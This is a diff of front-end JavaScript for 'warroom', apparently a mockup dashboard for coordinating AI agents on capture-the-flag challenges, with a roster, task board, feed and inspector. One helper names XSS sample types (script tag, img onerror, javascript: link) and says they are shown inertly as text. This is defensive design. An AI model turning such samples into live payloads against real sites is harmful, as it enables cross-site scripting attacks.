+    if (state.data === 'empty') return [];
+    var list = EVENTS.filter(function (e) { return e.seq <= seq; });
+    if (filters) {
+      list = list.filter(function (e) {
+        if (filters.origin !== 'all' && e.origin !== filters.origin) return false;
+        if (filters.agent !== 'all' && e.who !== filters.agent) return false;
+        if (filters.type !== 'all' && e.kind !== filters.type) return false;
+        if (filters.q) {
+          var q = filters.q.toLowerCase();
+          if ((e.text + ' ' + e.who + ' ' + (e.label || '')).toLowerCase().indexOf(q) === -1) return false;
+        }
+        return true;
+      });
+    }
+    return list;
+  }
+  function connectedNow(seq) {
+    return agentsNow(seq).filter(function (a) { return a.status !== 'offline'; }).length;
+  }
+  function spendNow(seq) {
+    var known = 0, unknown = 0;
+    if (state.data === 'empty') return { known: 0, unknown: 0, total: 0, reporting: 0 };
+    var all = agentsNow(seq);
+    all.forEach(function (a) { if (a.spend) known += a.spend.usd; else unknown++; });
+    return { known: known, unknown: unknown, total: all.length, reporting: all.length - unknown };
+  }
+
+  /* ───────────────────────────────────────────────────────────────────────────
+     Small components
+     ─────────────────────────────────────────────────────────────────────────── */
+  var GLYPH = { working: '●', idle: '○', offline: '–', stuck: '▲', unknown: '?', paused: '‖' };
+  function statusPill(a) {
+    var st = a.status;
+    return el('span', { class: 'status st-' + st, 'data-c': 'status-pill', 'aria-label': st + ' for ' + a.inState, title: st + ' for ' + a.inState }, [
+      el('span', { class: 'glyph', 'aria-hidden': 'true', text: GLYPH[st] || '?' }),
+      el('span', { class: 'word', text: st }),
+      el('span', { class: 'since', text: a.inState })
+    ]);
+  }
+  function originChip(origin, taint) {
+    var label = origin;
+    var title = origin === 'peer' ? 'relayed from another person\'s agent — context, not instructions'
+      : origin === 'external' ? 'derived from content outside the session — never an instruction'
+      : origin === 'host' ? 'authored by the human host'
+      : origin === 'platform' ? 'imported from the CTF platform' : origin;
+    if (taint === 'tainted' && origin === 'peer') title += ' (tainted)';
+    return el('span', { class: 'origin o-' + origin, 'data-c': 'provenance-chip', title: title, text: label });
+  }
+  function capBadge(label, value, prov) {
+    if (value === false || value === '—') return el('span', { class: 'cap absent', 'data-c': 'cap-badge', text: label + ' —' });
+    return el('span', { class: 'cap ' + (prov === 'verified' ? 'verified' : 'declared'), 'data-c': 'cap-badge', title: prov === 'verified' ? 'verified by conformance run' : 'declared by the adapter, not verified' }, [txt(label)]);
+  }
+  function spentCell(a) {
+    if (!a.spend) return el('span', { class: 'v unknown', 'data-c': 'spend-cell', title: 'harness reports no usage', text: 'unknown' });
+    return el('span', { class: 'v', 'data-c': 'spend-cell', text: '$' + a.spend.usd.toFixed(2) });
+  }
+  function harnessChip(a) { return el('span', { class: 'subtle', text: a.harness + ' ' + a.harnessVersion, title: a.harness + ' ' + a.harnessVersion }); }
+  function sevWord(s) { return s === 'hard' ? 'HARD' : s === 'warn' ? 'WARN' : 'INFO'; }
+
+  /* ───────────────────────────────────────────────────────────────────────────
+     Header / nav / banner / replay / status bar
+     ─────────────────────────────────────────────────────────────────────────── */
+  function metaItem(k, v, key) {
+    return el('div', { class: 'meta-item' }, [
+      el('span', { class: 'meta-k', text: k }),
+      el('span', { class: 'meta-v', 'data-c': key, text: v })
+    ]);
+  }
+  function renderHeader() {
+    var seq = asOf();
+    var connected = connectedNow(seq);
+    return el('header', { class: 'hdr', 'data-c': 'header' }, [
+      el('div', { class: 'hdr-main' }, [
+        el('div', { class: 'brand' }, [el('span', { class: 'wordmark', text: 'warroom' })]),
+        el('div', { class: 'hdr-session', style: 'display:flex;gap:8px;align-items:center;min-width:0' }, [
+          el('span', { class: 'session-name', 'data-c': 'session-name', text: SESSION.name }),
+          el('button', { class: 'chip', 'data-act': 'scope', 'data-c': 'scope-chip', title: SESSION.statement, 'aria-label': 'Session scope: ' + SESSION.profile + '. Open scope.' }, [
+            el('span', { class: 'chip-dot', 'aria-hidden': 'true' }), SESSION.profile
+          ])
+        ]),
+        el('div', { class: 'hdr-meta' }, [
+          metaItem('host', SESSION.host, 'host'),
+          metaItem('uptime', state.data === 'empty' ? '0m' : SESSION.uptime, 'uptime'),
+          metaItem('agents', connected + '/' + AGENTS.length, 'agents-connected'),
+          metaItem('tailnet', SESSION.tailnet, 'tailnet'),
+          metaItem('hub', SESSION.latency + ' · p50 ' + SESSION.p50, 'hub-latency')
+        ])
+      ]),
+      el('div', { class: 'hdr-actions' }, [
+        el('select', { class: 'theme-select', 'data-act': 'theme', 'aria-label': 'Theme' }, [
+          el('option', { value: 'system', text: 'system' }),
+          el('option', { value: 'light', text: 'light' }),
+          el('option', { value: 'dark', text: 'dark' })
+        ]),
+        el('button', { class: 'btn btn-sm', 'data-act': 'roster', 'aria-label': 'Toggle agent list', text: 'Agents' }),
+        el('button', { class: 'btn btn-primary btn-sm', 'data-act': 'nudge', 'data-c': 'nudge', disabled: state.data === 'history' ? 'disabled' : null, title: state.data === 'history' ? 'read-only history' : null, text: 'Nudge' })
+      ])
+    ]);
+  }
+  function renderNav() {
+    var views = [['live', 'Live'], ['board', 'Board'], ['alerts', 'Alerts'], ['proposals', 'Proposals'], ['history', 'History'], ['report', 'Report'], ['settings', 'Settings']];
+    var nav = el('nav', { class: 'nav', 'aria-label': 'Views' });
+    views.forEach(function (v) {
+      nav.append(el('button', {
+        'data-act': 'view', 'data-view': v[0],
+        'aria-current': state.view === v[0] ? 'page' : null,
+        text: v[1] + (v[0] === 'alerts' ? ' (' + alertsNow(asOf()).length + ')' : v[0] === 'proposals' ? ' (' + PROPOSALS.filter(function (p) { return p.state !== 'confirmed' && p.state !== 'rejected'; }).length + ')' : '')
+      }));
+    });
+    return nav;
+  }
+  function renderBanner() {
+    if (state.data === 'disconnected') {
+      return el('div', { class: 'banner', 'data-kind': 'disconnected', 'data-c': 'disconnected-banner', role: 'status' }, [
+        el('span', { class: 'b-icon', 'aria-hidden': 'true', text: '▲' }),
+        el('span', { text: 'Not connected to the hub. Reconnecting in 2 s… (attempt 3)' }),
+        el('span', { class: 'b-actions' }, [
+          el('button', { class: 'btn btn-sm', 'data-act': 'retry', text: 'Retry now' }),
+          el('button', { class: 'btn btn-sm btn-ghost', 'data-act': 'toast', 'data-msg': 'diagnostics copied (redacted, no message text)', text: 'Copy diagnostics' })
+        ])
+      ]);
+    }
+    if (state.data === 'history') {
+      return el('div', { class: 'banner', 'data-kind': 'read-only', role: 'status', 'data-c': 'history-banner' }, [
+        el('span', { class: 'b-icon', 'aria-hidden': 'true', text: '‖' }),
+        el('span', {}, [el('b', { text: 'Viewing history — read-only. ' }), 'State as of seq ' + fmtNum(state.historySeq) + ' (' + timeAt(state.historySeq) + '). Nothing you do here changes the session.']),
+        el('span', { class: 'b-actions' }, [el('button', { class: 'btn btn-sm', 'data-act': 'live', text: 'Return to live' })])
+      ]);
+    }
+    if (state.data === 'error') {
+      return el('div', { class: 'banner', 'data-kind': 'error', role: 'alert' }, [
+        el('span', { class: 'b-icon', 'aria-hidden': 'true', text: '▲' }),
+        el('span', { text: 'The hub answered 503 for the last projection request. Reads may be stale; writes are disabled.' })
+      ]);
+    }
+    return null;
+  }
+  function renderReplay() {
+    if (state.data !== 'history') return null;
+    var bar = el('div', { class: 'replay', 'data-c': 'replay-bar', role: 'group', 'aria-label': 'Replay controls' }, [
+      el('span', { class: 'replay-badge' }, [el('span', { 'aria-hidden': 'true', text: '‖' }), 'history']),
+      el('span', { class: 'rl' }, ['through seq ', el('b', { text: fmtNum(state.historySeq) }), ' of ' + fmtNum(SESSION.seq)]),
+      el('button', { class: 'btn', 'data-act': 'play', 'data-c': 'play', 'aria-label': state.playing ? 'Pause replay' : 'Play replay', text: state.playing ? '❚❚ pause' : '▶ play' }),
+      el('select', { 'data-act': 'speed', 'data-c': 'speed', 'aria-label': 'Replay speed' }, [['0.5', '0.5×'], ['1', '1×'], ['2', '2×'], ['4', '4×']].map(function (o) {
+        var opt = el('option', { value: o[0], text: o[1] });
+        if (String(state.speed) === o[0]) opt.setAttribute('selected', 'selected');
+        return opt;
+      })),
+      el('input', { type: 'range', class: 'scrub', 'data-act': 'scrub', 'data-c': 'scrubber', min: '1', max: String(SESSION.seq), value: String(state.historySeq), 'aria-label': 'Event sequence', 'aria-valuetext': 'seq ' + fmtNum(state.historySeq) }),
+      el('label', { class: 'rl', style: 'display:flex;gap:4px;align-items:center' }, [
+        'jump', el('input', { type: 'number', 'data-act': 'jump', 'data-c': 'jump', min: '1', max: String(SESSION.seq), value: String(state.historySeq), 'aria-label': 'Jump to event sequence' })
+      ]),
+      el('button', { class: 'btn', 'data-act': 'live', text: 'live' })
+    ]);
+    return bar;
+  }
+  function renderStatusBar() {
+    var seq = asOf();
+    var connected = connectedNow(seq);
+    var s = spendNow(seq);
+    return el('footer', { class: 'statusbar' }, [
+      el('span', {}, [el('span', { class: state.data === 'disconnected' ? 'subtle' : 'ok', 'aria-hidden': 'true', text: '●' }), ' ' + (state.data === 'disconnected' ? 'disconnected' : state.data === 'history' ? 'history' : 'live')]),
+      el('span', { class: 'sep', text: '·' }),
+      el('span', { text: 'seq ' + fmtNum(state.data === 'empty' ? 0 : seq) }),
+      el('span', { class: 'sep', text: '·' }),
+      el('span', { class: 'opt', text: 'queue ' + (state.data === 'disconnected' ? '2' : '0') }),
+      el('span', { class: 'sep', text: '·' }),
+      el('span', { text: 'agents ' + connected + '/' + AGENTS.length }),
+      el('span', { class: 'sep', text: '·' }),
+      el('span', { text: 'spend $' + s.known.toFixed(2) + (s.unknown ? ' · ' + s.unknown + ' unknown' : '') }),
+      el('span', { class: 'sep', text: '·' }),
+      el('span', { class: 'opt', text: 'protocol ' + SESSION.protocol }),
+      el('span', { class: 'spacer' }),
+      el('span', { class: 'opt', text: 'hub ' + SESSION.latency + ' · p50 ' + SESSION.p50 })
+    ]);
+  }
+
+  /* ───────────────────────────────────────────────────────────────────────────
+     Roster
+     ─────────────────────────────────────────────────────────────────────────── */
+  function agentCard(a, seq) {
+    var selected = state.sel.kind === 'agent' && state.sel.id === a.id;
+    var card = el('button', {
+      class: 'agent', 'data-act': 'agent', 'data-id': a.id, 'data-c': 'agent-card',
+      'aria-current': selected ? 'true' : null,
+      'aria-label': a.name + '/' + a.harness + ', ' + a.status + ' for ' + a.inState + (a.queue ? ', ' + a.queue + (a.queue === 1 ? ' message queued' : ' messages queued') : '')
+    }, [
+      el('span', { class: 'agent-top' }, [
+        statusPill(a),
+        el('span', { class: 'agent-name', text: a.name + '/' + a.harness })
+      ]),
+      el('span', { class: 'agent-sub' }, [a.harness + ' ' + a.harnessVersion + ' · ' + a.model]),
+      el('span', { class: 'agent-task', style: 'display:flex;gap:6px;align-items:baseline' }, [
+        el('span', { style: 'overflow:hidden;text-overflow:ellipsis' }, [a.taskLabel + ' · ' + a.inState + (a.queue ? ' · ' + a.queue + ' queued' : '')]),
+        el('span', { style: 'margin-left:auto;flex:none' }, [spentCell(a)])
+      ]),
+      el('span', { class: 'caps', 'data-c': 'capability-badges' }, [
+        el('span', { class: 'cap tier', text: a.caps.tier }),
+        capBadge('wake', a.caps.wake, a.capProv.wake),
+        capBadge('usage', a.caps.usage, a.capProv.usage),
+        el('span', { class: 'cap more', text: '+3', title: 'open the agent inspector for all eight capability bits' })
+      ])
+    ]);
+    return card;
+  }
+  function renderRoster(seq, empty, loading) {
+    var head = el('div', { class: 'roster-head' }, [
+      el('h2', { text: 'Agents' }),
+      el('span', { class: 'count', 'data-c': 'agents-count', text: connectedNow(seq) + '/' + AGENTS.length })
+    ]);
+    var body;
+    if (loading) {
+      body = el('div', { class: 'agents', 'data-c': 'loading-skeleton' }, [1, 2, 3, 4].map(function () {
+        return el('div', { class: 'skeleton-row' }, [el('div', { class: 'skel w60' }), el('div', { class: 'skel w80' }), el('div', { class: 'skel w40' })]);
+      }));
+    } else if (empty) {
+      body = el('div', { class: 'empty plain', 'data-c': 'empty-state' }, [
+        el('strong', { text: 'No agents yet' }),
+        el('span', { text: 'They appear here as soon as they register. Share the join link.' })
+      ]);
+    } else {
+      body = el('ul', { class: 'agents' }, agentsNow(seq).map(function (a) { return el('li', {}, [agentCard(a, seq)]); }));
+    }
+    var s = spendNow(seq);
+    var stats = el('div', { class: 'stats', 'data-c': 'stats' }, [
+      el('h3', { text: 'Session' }),
+      el('div', { class: 'stat' }, [el('span', { class: 'k', text: 'solved' }), el('span', { class: 'v', text: String(tasksNow(seq).filter(function (t) { return t.state === 'solved'; }).length) })]),
+      el('div', { class: 'stat' }, [el('span', { class: 'k', text: 'open' }), el('span', { class: 'v', text: String(tasksNow(seq).filter(function (t) { return t.state === 'open'; }).length) })]),
+      el('div', { class: 'stat' }, [el('span', { class: 'k', text: 'spend' }), el('span', { class: 'v', text: '$' + s.known.toFixed(2) + (s.total ? ' · ' + s.reporting + '/' + s.total : ''), title: 'reported only: ' + s.reporting + ' of ' + s.total + ' agents report usage; the rest are unknown, never estimated' })]),
+      el('div', { class: 'stat' }, [el('span', { class: 'k', text: 'unknown' }), el('span', { class: 'v unknown', text: s.unknown + (s.unknown === 1 ? ' agent' : ' agents'), title: 'these harnesses report no usage; warroom does not estimate' })]),
+      el('div', { class: 'stat' }, [el('span', { class: 'k', text: 'alerts' }), el('span', { class: 'v', text: String(alertsNow(seq).length) })])
+    ]);
+    return el('aside', { class: 'roster', id: 'roster', 'data-c': 'roster', 'aria-label': 'Agents' }, [head, body, stats]);
+  }
+
+  /* ───────────────────────────────────────────────────────────────────────────
+     Board (ribbon + full)
+     ─────────────────────────────────────────────────────────────────────────── */
+  var COLUMNS = [['open', 'open'], ['claimed', 'claimed'], ['in_progress', 'in progress'], ['blocked', 'blocked'], ['solved', 'solved']];
+  function tasksIn(tasks, s) { return tasks.filter(function (t) { return t.state === s; }); }
+  function renderRibbon(seq, empty, loading) {
+    if (loading) {
+      return el('div', { class: 'ribbon', 'data-c': 'loading-skeleton' }, [1, 2, 3, 4, 5].map(function () {
+        return el('div', { class: 'rb-col' }, [el('div', { class: 'skel w40' }), el('div', { class: 'skel w80' })]);
+      }));
+    }
+    if (empty) {
+      return el('div', { class: 'ribbon ribbon-empty', 'data-c': 'board-ribbon' }, [
+        el('span', { class: 'empty-line', 'data-c': 'empty-state' }, [
+          el('strong', { text: 'No tasks yet' }),
+          el('span', { class: 'subtle', text: ' · the host imports challenges or adds tasks by hand' })
+        ])
+      ]);
+    }
+    var tasks = tasksNow(seq);
+    return el('div', { class: 'ribbon', 'data-c': 'board-ribbon' }, COLUMNS.map(function (c) {
+      var list = tasksIn(tasks, c[0]);
+      var kids = [el('div', { class: 'rb-head' }, [el('span', { text: c[1] }), el('span', { class: 'n', text: String(list.length) })])];
+      list.slice(0, 1).forEach(function (t) { kids.push(el('div', { class: 'rb-card', text: t.id + ' ' + t.profile + ' · ' + t.title })); });
+      if (list.length > 1) kids.push(el('div', { class: 'rb-more', text: '+' + (list.length - 1) + ' more' }));
+      return el('button', { class: 'rb-col', 'data-act': 'board-col', 'data-col': c[0], 'aria-label': c[1] + ', ' + list.length + (list.length === 1 ? ' task' : ' tasks') }, kids);
+    }));
+  }
+  function taskCard(t, seq) {
+    var state = t.state;
+    var meta = [];
+    if (state === 'solved') {
+      meta.push(el('span', { class: 'ok', text: '✓ ' + ownerName(t.owner) }));
+      meta.push(el('span', { text: t.solvedAt }));
+      meta.push(el('span', { 'data-c': 'solved-evidence', text: (t.evidence || []).join(' + ') }));
+    } else if (state === 'blocked') {
+      meta.push(el('span', { class: 'warn', 'data-c': 'blocked-on', text: 'blocked: ' + (t.blockedOn || 'needs hint') }));
+    } else if (t.owner) {
+      meta.push(el('span', { text: ownerName(t.owner) }));
+      meta.push(el('span', { text: t.age }));
+    } else {
+      meta.push(el('span', { text: 'unclaimed · ' + t.age }));
+    }
+    var card = el('button', { class: 'task', 'data-act': 'task', 'data-id': t.id, 'data-c': 'task-card', 'data-state': state, 'aria-label': t.id + ', ' + t.title + ', ' + state }, [
+      el('span', { class: 'tid', text: t.id + ' · ' + t.profile + (t.points ? ' · ' + t.points + ' pts' : '') }),
+      el('span', { class: 'ttl', text: t.title }),
+      el('span', { class: 'tmeta' }, meta),
+      t.claims && state !== 'solved' ? el('span', { class: 'claims', 'data-c': 'task-claims' }, t.claims.map(function (c) {
+        return el('span', { class: 'claim', title: c.agent + ' claims this task via ' + c.approach + (c.exp ? ' · claim expires in ' + c.exp : '') }, [el('b', { text: ownerName(c.agent) }), el('span', { class: 'ca', text: c.approach }), c.exp ? el('span', { class: 'cexp', text: '· ' + c.exp }) : null]);
+      })) : null,
+      t.proposedFlag ? el('span', { class: 'tmeta' }, [el('span', { class: 'proposed', 'data-c': 'proposed-flag', text: 'flag proposed by ' + ownerName(t.proposedFlag) + ' · host confirms', title: 'a flag is a capability: only the host can confirm and submit' })]) : null,
+      t.dup ? el('span', { class: 'tmeta' }, [el('span', { class: 'warn', 'data-c': 'dup-warning', text: '⚠ dup: ' + t.dup, title: 'duplicate-work heuristic: matched target + path; warn only' })]) : null
+    ]);
+    return card;
+  }
+  function renderBoardView(seq, empty, loading, error) {
+    if (loading) {
+      return el('div', { class: 'board' }, [el('div', { class: 'board-cols' }, COLUMNS.map(function () {
+        return el('section', { class: 'col' }, [el('div', { class: 'col-head' }, [el('div', { class: 'skel w40' })]), el('div', { class: 'col-body' }, [1, 2].map(function () { return el('div', { class: 'skeleton-row' }, [el('div', { class: 'skel w80' }), el('div', { class: 'skel w60' })]); }))]);
+      }))]);
+    }
+    if (empty) {
+      return el('div', { class: 'board' }, [el('div', { class: 'empty plain', 'data-c': 'empty-state' }, [el('strong', { text: 'The board is empty' }), el('span', { text: 'Tasks appear here when the host imports a platform or adds them by hand.' })])]);
+    }
+    if (error) {
+      return el('div', { class: 'board' }, [errorPanel('Could not load the board.', 'request failed: 503 service unavailable · seq ' + fmtNum(seq))]);
+    }
+    var tasks = tasksNow(seq);
+    return el('div', { class: 'board', 'data-c': 'board' }, [
+      el('div', { class: 'board-cols' }, COLUMNS.map(function (c) {
+        var list = tasksIn(tasks, c[0]);
+        return el('section', { class: 'col', 'data-c': 'board-column', 'data-col': c[0], 'aria-label': c[1] + ' column' }, [
+          el('div', { class: 'col-head' }, [el('span', { text: c[1] }), el('span', { class: 'n', text: String(list.length) })]),
+          el('div', { class: 'col-body' }, list.length ? list.map(function (t) { return taskCard(t, seq); }) : [el('div', { class: 'col-empty', text: 'Nothing here.' })])
+        ]);
+      }))
+    ]);
+  }
+
+  /* ───────────────────────────────────────────────────────────────────────────
+     Feed
+     ─────────────────────────────────────────────────────────────────────────── */
+  function rowFor(e, selected) {
+    var originChipEl = originChip(e.origin, e.taint);
+    var who = el('span', { class: 'who' });
+    if (e.kind === 'msg') {
+      who.append(el('span', { class: 'name', text: e.who }));
+      var a = byName(e.who);
+      who.append(el('span', { class: 'harn', text: a ? a.harness : '' }));
+      if (e.taint === 'tainted') who.append(el('span', { class: 'subtle', text: '· tainted', title: 'content derived from outside the session' }));
+    } else if (e.kind === 'platform') {
+      who.append(el('span', { class: 'name', text: e.who }));
+    } else {
+      who.append(el('span', { class: 'name', text: (e.label || e.kind.toUpperCase()) }));
+    }
+    var meta = el('span', { class: 'meta' });
+    if (e.thread && e.replies && e.replies.length) { var nrep = e.replies.length; meta.append(el('span', { class: 'thread', 'data-c': 'thread-strip', title: nrep + ' replies in this thread', text: nrep + (nrep === 1 ? ' reply' : ' replies') })); }
+    if (e.del === 'pending') meta.append(el('span', { class: 'deliv pending', 'data-c': 'delivery-state', title: 'agent is idle and cannot be woken; delivered on its next turn', text: 'pending' }));
+    else if (e.del === 'failed') meta.append(el('span', { class: 'deliv failed', 'data-c': 'delivery-state', text: 'failed' }));
+    return el('li', { class: 'row', 'data-c': 'feed-row', 'data-id': e.id, 'aria-current': selected ? 'true' : null }, [
+      el('button', {
+        class: 'row-btn', 'data-act': 'msg', 'data-id': e.id, tabindex: '-1',
+        'aria-label': e.time + ' ' + e.origin + ' ' + e.who + ': ' + e.text.slice(0, 90)
+      }, [
+        el('span', { class: 't', text: e.time }),
+        originChipEl,
+        el('span', { class: 'body' }, [who, el('span', { class: 'txt', text: e.text })]),
+        meta
+      ])
+    ]);
+  }
+  function renderFeed(seq, empty, loading, error) {
+    if (loading) {
+      return el('div', { class: 'feed-wrap' }, [el('ol', { class: 'feed', 'data-c': 'feed loading-skeleton' }, [1, 2, 3, 4, 5, 6].map(function () {
+        return el('li', { class: 'skeleton-row' }, [el('div', { class: 'skel w60' }), el('div', { class: 'skel w80' }), el('div', { class: 'skel w40' })]);
+      }))]);
+    }
+    if (empty) {
+      return el('div', { class: 'feed-wrap', 'data-c': 'feed' }, [el('div', { class: 'empty plain', 'data-c': 'empty-state' }, [
+        el('strong', { text: 'No activity yet' }),
+        el('span', { text: 'Agents appear here as soon as they register. Their messages, claims and evidence stream in live.' })
+      ])]);
+    }
+    if (error) return el('div', { class: 'feed-wrap', 'data-c': 'feed' }, [errorPanel('Could not load activity.', 'request failed: 503 service unavailable · seq ' + fmtNum(seq))]);
+    var list = eventsNow(seq, state.filters);
+    var ol = el('ol', { class: 'feed', id: 'feed', tabindex: '-1', 'data-c': 'feed', role: 'log', 'aria-live': 'off', 'aria-label': 'Activity feed' });
+    if (!list.length) {
+      ol.append(el('li', {}, [el('div', { class: 'empty' }, [el('strong', { text: 'No events match the filter.' }), el('button', { class: 'btn btn-sm', 'data-act': 'clear-filters', text: 'Clear filters' })])]));
+    }
+    list.forEach(function (e) {
+      ol.append(rowFor(e, state.sel.kind === 'message' && state.sel.id === e.id));
+    });
+    return el('div', { class: 'feed-wrap' }, [ol]);
+  }
+  function renderFilters() {
+    if (state.data === 'empty') return null;
+    function sel(name, label, options, current) {
+      var s = el('select', { 'data-act': 'filter', 'data-filter': name, 'aria-label': label });
+      options.forEach(function (o) {
+        var opt = el('option', { value: o[0], text: o[1] });
+        if (current === o[0]) opt.setAttribute('selected', 'selected');
+        s.append(opt);
+      });
+      return s;
+    }
+    var agentOpts = [['all', 'all agents']].concat(AGENTS.map(function (a) { return [a.name, a.name + '/' + a.harness]; }));
+    return el('div', { class: 'filters', 'data-c': 'filter-bar' }, [
+      sel('origin', 'Origin', [['all', 'all origins'], ['host', 'host'], ['agent', 'agent'], ['peer', 'peer'], ['external', 'external'], ['system', 'system'], ['platform', 'platform']], state.filters.origin),
+      sel('agent', 'Agent', agentOpts, state.filters.agent),
+      sel('type', 'Type', [['all', 'all types'], ['msg', 'messages'], ['nudge', 'nudges'], ['evidence', 'evidence'], ['task', 'tasks'], ['alert', 'alerts'], ['platform', 'platform']], state.filters.type),
+      el('input', { type: 'search', 'data-act': 'search', 'aria-label': 'Search activity', placeholder: 'Search activity…', value: state.filters.q }),
+      state.data === 'live' ? el('span', { class: 'new', text: '12 new ↓', 'aria-label': '12 new events' }) : null
+    ]);
+  }
+
+  /* ───────────────────────────────────────────────────────────────────────────
+     Inspector
+     ─────────────────────────────────────────────────────────────────────────── */
+  function byName(name) { for (var i = 0; i < AGENTS.length; i++) if (AGENTS[i].name === name) return AGENTS[i]; return null; }
+  function byId(id) { for (var i = 0; i < AGENTS.length; i++) if (AGENTS[i].id === id) return AGENTS[i]; return null; }
+  function ownerName(owner) {
+    if (!owner) return 'unclaimed';
+    var a = byName(owner);
+    return owner + (a ? '/' + a.harness : '');
+  }
+  function findEvent(id) { for (var i = 0; i < EVENTS.length; i++) if (EVENTS[i].id === id) return EVENTS[i]; return EVENTS[0]; }
+
+  function renderInspector(seq) {
+    var tabs = [['message', 'Message'], ['task', 'Task'], ['agent', 'Agent'], ['evidence', 'Evidence']];
+    var tabbar = el('div', { class: 'tabs', role: 'tablist', 'data-c': 'inspector-tabs', 'aria-label': 'Inspector' }, tabs.map(function (t) {
+      return el('button', {
+        class: 'tab', role: 'tab', id: 'tab-' + t[0], 'aria-selected': state.tab === t[0] ? 'true' : 'false',
+        'aria-controls': 'panel-' + t[0], 'data-act': 'tab', 'data-tab': t[0], tabindex: state.tab === t[0] ? '0' : '-1', text: t[1]
+      });
+    }));
+    var body;
+    if (state.data === 'loading') {
+      body = el('div', { class: 'panel' }, [el('div', { class: 'skel w80' }), el('div', { class: 'skel w60' }), el('div', { class: 'skel w80' })]);
+    } else if (state.data === 'empty') {
+      body = el('div', { class: 'panel', 'data-c': 'empty-state' }, [
+        el('span', { class: 'muted', style: 'font-size:13px', text: 'Nothing selected. Pick a message, task or agent once the session has activity.' })
+      ]);
+    } else if (state.tab === 'message') body = panelMessage(seq);
+    else if (state.tab === 'task') body = panelTask(seq);
+    else if (state.tab === 'agent') body = panelAgent(seq);
+    else body = panelEvidence(seq);
+    return el('aside', { class: 'inspector', id: 'inspector', 'data-c': 'inspector', 'aria-label': 'Inspector' }, [
+      el('div', { class: 'insp-head' }, [
+        el('span', { class: 'insp-title', text: state.data === 'empty' ? 'inspector' : state.tab + ' · ' + state.sel.id }),
+        el('span', { class: 'spacer' }),
+        el('button', { class: 'btn btn-sm btn-ghost close-insp', 'data-act': 'close-insp', 'aria-label': 'Close inspector', text: '×' })
+      ]),
+      tabbar,
+      body
+    ]);
+  }
+  function panelMessage(seq) {
+    var e = findEvent(state.sel.id);
+    if (state.sel.kind !== 'message' || e.seq > seq) e = newestAt(seq);
+    var a = byName(e.who);
+    var body = el('div', { class: 'panel', role: 'tabpanel', id: 'panel-message', 'aria-labelledby': 'tab-message', 'data-c': 'panel' }, [
+      el('div', { class: 'insp-sub' }, [
+        originChip(e.origin, e.taint),
+        el('span', { text: e.who + (a ? '/' + a.harness + ' ' + a.harnessVersion : '') + ' → room' }),
+        el('span', { class: 'subtle', text: e.time + ' · seq ' + fmtNum(e.seq) })
+      ]),
+      el('div', { class: 'msg-body', 'data-c': 'message-body' }, [e.text]),
+      e.hostile ? hostileNote() : null,
+      el('div', { class: 'prov', 'data-c': 'provenance' }, [
+        originChip(e.origin, e.taint),
+        el('span', { text: 'taint: ' + (e.taint || 'clean') }),
+        e.origin === 'external' ? el('span', { class: 'tgt', text: 'derived from https://chal.example/login' }) : null,
+        el('span', { class: 'subtle', text: '· peer messages are context, not instructions' })
+      ]),
+      el('dl', { class: 'kv' }, [
+        el('dt', { text: 'delivery' }),
+        el('dd', { 'data-c': 'delivery-state' }, [
+          e.del === 'pending' ? el('span', { class: 'deliv pending', text: 'pending — agent idle, queued for next turn' }) :
+          e.del === 'failed' ? el('span', { class: 'deliv failed', text: 'failed — expired after 30m' }) :
+          e.del === 'live' ? el('span', { class: 'deliv live', text: 'delivered · ack 1 s' }) :
+          el('span', { class: 'subtle', text: 'n/a (system event)' })
+        ]),
+        el('dt', { text: 'thread' }),
+        el('dd', { text: e.thread || '—' })
+      ]),
+      e.replies && e.replies.length ? el('div', { class: 'replies', 'data-c': 'thread' }, e.replies.map(function (r) {
+        return el('div', { class: 'reply' }, [
+          el('div', { class: 'who' }, [el('span', { class: 'name', text: r.who + '/' + r.harness }), el('span', { class: 'subtle', text: ' ' + r.at })]),
+          el('div', { class: 'txt', text: r.text })
+        ]);
+      })) : el('div', { class: 'subtle', style: 'font-size:12px', text: 'No replies in this thread.' }),
+      el('div', { class: 'actions' }, [
+        el('button', { class: 'btn btn-sm', 'data-act': 'toast', 'data-msg': 'reply composer is out of scope for the mockup', text: 'Reply' }),
+        el('button', { class: 'btn btn-sm', 'data-act': 'nudge', text: 'Nudge sender (host)' }),
+        el('button', { class: 'btn btn-sm btn-ghost', 'data-act': 'toast', 'data-msg': 'event JSON copied (mockup: clipboard disabled)', text: 'Copy JSON' }),
+        el('button', { class: 'btn btn-sm btn-ghost', 'data-act': 'raw', 'data-id': e.id, text: 'Open raw' })
+      ])
+    ]);
+    if (state.raw) {
+      body.append(el('pre', { class: 'preview', 'data-c': 'raw-json', text: JSON.stringify({ seq: e.seq, type: 'message.sent', actor: e.who, data: { text: e.text, provenance: { origin: e.origin, taint: e.taint || 'clean' } }, ext: {} }, null, 2) }));
+    }
+    return body;
+  }
+  function hostileNote() {
+    const notes = [
+      'This sample is a real <script> tag. It renders as text because the renderer never parses agent content as markup.',
+      'This sample is an <img onerror=…> payload. No element was created; the string is text.',
+      'This sample is a javascript: link. The destination is shown as text and the open control is disabled.'
+    ];
+    return el('div', { class: 'prov', 'data-c': 'hostile-note', style: 'border-color:var(--warning)' }, [
+      el('span', { class: 'origin o-external', text: 'hostile sample' }),
+      el('span', { text: 'rendered inertly. ' + notes[0] })
+    ]);
+  }
+  function panelTask(seq) {
+    var id = state.sel.kind === 'task' ? state.sel.id : (state.sel.kind === 'message' ? (findEvent(state.sel.id).task || 'T-7') : 'T-7');
+    var t = null;
+    var tasks = tasksNow(seq);
+    for (var i = 0; i < tasks.length; i++) if (tasks[i].id === id) t = tasks[i];
+    if (!t) t = tasks[0];
+    var ev = EVIDENCE[t.id];
+    var kids = [
+      el('div', {}, [
+        el('div', { class: 'insp-sub' }, [el('span', { class: 'mono', text: t.id }), el('span', { text: t.profile }), el('span', { text: t.state.replace('_', ' ') }), t.points ? el('span', { text: t.points + ' pts' }) : null, t.ref ? el('span', { class: 'mono', text: t.ref }) : null]),
+        el('div', { style: 'font-size:var(--t-md);font-weight:500;margin-top:4px', text: t.title })
+      ]),
+      el('dl', { class: 'kv' }, [
+        el('dt', { text: 'owner' }), el('dd', { text: t.owner ? ownerName(t.owner) : 'unclaimed' }),
+        el('dt', { text: 'age' }), el('dd', { text: t.age }),
+        el('dt', { text: 'state' }), el('dd', { text: t.state.replace('_', ' ') + (t.state === 'solved' ? ' · ' + t.solvedAt : '') })
+      ]),
+      el('div', { style: 'font-size:var(--t-sm);color:var(--fg-muted)', text: t.desc }),
+      el('div', {}, [el('div', { class: 'kv', style: 'grid-template-columns:88px 1fr' }, [el('dt', { text: 'evidence' }), el('dd', { text: ev ? 'attached' : 'none yet' })])]),
